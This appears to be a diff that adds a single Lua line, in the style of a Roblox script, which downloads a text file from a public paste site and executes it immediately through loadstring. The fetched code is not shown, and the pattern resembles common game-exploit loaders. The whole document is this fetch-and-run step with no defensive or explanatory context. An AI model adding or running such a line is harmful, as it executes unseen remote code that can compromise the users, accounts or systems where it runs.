@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://dpaste.com/F7SKL8PZF.txt", true))()
